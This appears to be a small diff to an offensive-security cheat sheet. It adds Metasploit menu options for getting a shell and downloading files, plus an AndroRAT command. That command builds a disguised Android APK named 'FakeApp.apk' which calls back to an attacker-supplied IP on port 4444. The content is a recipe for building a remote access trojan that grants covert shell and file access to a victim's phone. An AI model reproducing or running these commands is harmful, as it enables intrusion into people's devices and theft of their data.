@@ -1445,4 +1445,13 @@ Metasploit:
 
 `3 (Connect new phone)`
 
+`4 (Get a shell)`
+
+`9 (download files or directories)`
+
+
+**AndroRAT**
+
+ python3 androRAT.py --build -i [YOURIP] -p 4444 -o FakeApp.apk
+
 
